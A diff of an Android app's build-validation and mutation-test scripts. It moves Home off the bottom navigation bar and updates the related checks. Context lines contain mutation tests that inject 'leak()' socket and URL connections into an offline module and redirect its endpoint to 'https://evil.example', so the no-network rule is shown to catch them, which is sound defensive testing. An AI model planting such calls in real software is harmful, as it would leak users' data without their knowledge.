@@ -416,14 +416,17 @@ if not re.search(r"val displayMinHeight: Dp = [1-9]\d*\.dp", theme):
 # C15 the declared nav: the island is Calc | Sheet | Home | Measure | Tools in that order (#1893: Home replaced the AI page); Configs is NOT on it - it is the
 # only section off the bar, opened by the shared first row's Configs button (libs:ui-nav-bars); the Sheet and Home
 # pages each have their renderer; Jev's attachments take the camera and the microphone through the two gates.
-want_bar = ["calculator", "sheet", "home", "measure", "toolkit"]
-want_label = ["Calc", "Sheet", "Home", "Measure", "Tools"]
+want_bar = ["calculator", "sheet", "measure", "toolkit"]
+want_label = ["Calc", "Sheet", "Measure", "Tools"]
+home_kt = open(os.path.join(app, "app/src/commonMain/kotlin/com/diegonmarcos/cloudcalc/ui/HomeScreen.kt"), encoding="utf-8").read()
+if "FleetHomeGrid(Declarations.nav.sections" not in home_kt or "Declarations.homeTree.forEach" not in home_kt:
+    bad.append("C15 Home must draw the generated grid above its tool tree (#2499)")
 if bar != want_bar:
     bad.append("C15 ui.bottom_nav must be exactly %s, found %s" % (want_bar, bar))
 labels = [next((x["label"] for x in sections if x["id"] == b), None) for b in bar]
 if labels != want_label:
     bad.append("C15 the bar's labels must be %s, found %s" % (want_label, labels))
-off = [x for x in sections if x["id"] not in bar]
+off = [x for x in sections if x["id"] not in bar and x["id"] != "home"]   # #2499 Home is in the first row
 if len(off) != 1 or [p["id"] for p in off[0].get("pages", [])] != ["configs"]:
     bad.append("C15 exactly one section may be off the bar and it must hold the single page `configs`, found %s" % [x["id"] for x in off])
 for x in sections:
@@ -640,8 +643,8 @@ JV='jev/src/commonMain/kotlin/com/diegonmarcos/cloudcalc/jev'
 mutate router-online "$JV/JevRouter.kt" 's + "\nprivate fun leak() = java.net.Socket(\"x\", 1)\n"' "C6 JevRouter.kt uses the network"
 mutate url-in-decisions "$JV/Decisions.kt" 's.replace("post(cfg.endpoint, cfg.timeoutMs,", "post(\"https://evil.example\", cfg.timeoutMs,")' "C6 jev/Decisions.kt spells a URL"
 mutate decisions-online "$JV/Decisions.kt" 's + "\nprivate fun leak() = java.net.URL(\"x\").openConnection()\n"' "C6 Decisions.kt uses the network"
-mutate bottom-nav-orphan build.json 's.replace("\"bottom_nav\": [\"calculator\", \"sheet\", \"home\", \"measure\", \"toolkit\"]", "\"bottom_nav\": [\"calculator\", \"sheet\", \"home\", \"measure\", \"nowhere\"]")' "C1 ui.bottom_nav names nowhere"
-mutate bottom-nav-six build.json 's.replace("\"bottom_nav\": [\"calculator\", \"sheet\", \"home\", \"measure\", \"toolkit\"]", "\"bottom_nav\": [\"calculator\", \"sheet\", \"home\", \"measure\", \"toolkit\", \"a\"]")' "C1 ui.bottom_nav must hold one to five"
+mutate bottom-nav-orphan build.json 's.replace("\"bottom_nav\": [\"calculator\", \"sheet\", \"measure\", \"toolkit\"]", "\"bottom_nav\": [\"calculator\", \"sheet\", \"measure\", \"nowhere\"]")' "C1 ui.bottom_nav names nowhere"
+mutate bottom-nav-six build.json 's.replace("\"bottom_nav\": [\"calculator\", \"sheet\", \"measure\", \"toolkit\"]", "\"bottom_nav\": [\"calculator\", \"sheet\", \"measure\", \"toolkit\", \"a\", \"b\"]")' "C1 ui.bottom_nav must hold one to five"
 mutate default-off-bar build.json 's.replace("\"default_section\": \"calculator\"", "\"default_section\": \"history\"")' "C1 ui.default_section"
 mutate section-icon build.json 's.replace("\"icon\": \"speed\"", "\"icon\": \"spd\"")' "C3 tab measure icon"
 mutate jev-tool-no-mode build.json 's.replace("\"mode\": \"unit_length\"", "\"mode\": \"unitz\"")' "C11 jev tool units names mode unitz"
@@ -699,8 +702,8 @@ mutate sensor-needs-nothing build.json 's.replace("\"ambient_temperature\"\n    
 mutate sensor-perm-undeclared app/src/main/AndroidManifest.xml 's.replace("<uses-permission android:name=\"android.permission.BODY_SENSORS\" />", "")' "needs BODY_SENSORS, which the manifest does not declare"
 mutate sensor-group-unshown build.json 's.replace("\"spec\": {\n          \"group\": \"activity\"", "\"spec\": {\n          \"group\": \"activityx\"")' "has no sensor_group mode"
 mutate sensor-perm-auto "$J/ui/SensorScreens.kt" 's + "\nprivate fun auto(l: androidx.activity.result.ActivityResultLauncher<String>) = l.launch(\"x\")\n"' "asks for a permission outside a tap"
-mutate nav-order-swapped build.json 's.replace("\"bottom_nav\": [\"calculator\", \"sheet\", \"home\"", "\"bottom_nav\": [\"calculator\", \"home\", \"sheet\"")' "C15 ui.bottom_nav must be exactly"
-mutate configs-on-bar build.json 's.replace("\"bottom_nav\": [\"calculator\", \"sheet\", \"home\", \"measure\", \"toolkit\"]", "\"bottom_nav\": [\"calculator\", \"sheet\", \"home\", \"measure\", \"settings\"]")' "C15 ui.bottom_nav must be exactly"
+mutate nav-order-swapped build.json 's.replace("\"bottom_nav\": [\"calculator\", \"sheet\"", "\"bottom_nav\": [\"sheet\", \"calculator\"")' "C15 ui.bottom_nav must be exactly"
+mutate configs-on-bar build.json 's.replace("\"bottom_nav\": [\"calculator\", \"sheet\", \"measure\", \"toolkit\"]", "\"bottom_nav\": [\"calculator\", \"sheet\", \"measure\", \"settings\"]")' "C15 ui.bottom_nav must be exactly"
 mutate radio-bt-page-gone build.json 's.replace("\"id\": \"bluetooth\",\n            \"label\"", "\"id\": \"bluetoothx\",\n            \"label\"", 1)' "C17 the measure section must hold the bluetooth page"
 mutate radio-nfc-tab-typo build.json 's.replace("\"tab\": \"history\"\n        },\n        \"_doc\": \"#1264 libs:nfc", "\"tab\": \"histroy\"\n        },\n        \"_doc\": \"#1264 libs:nfc", 1)' "C17 mode nfc_history names NfcTab"
 mutate radio-wifi-switch-trailing "$J/ui/RadioScreens.kt" 's.replace(", onOpenTab = { next -> state.show(\"wifi_\" + next.id) })", ") { next -> state.show(\"wifi_\" + next.id) }", 1)' "C17 ui/RadioScreens.kt must pass WifiPanel"
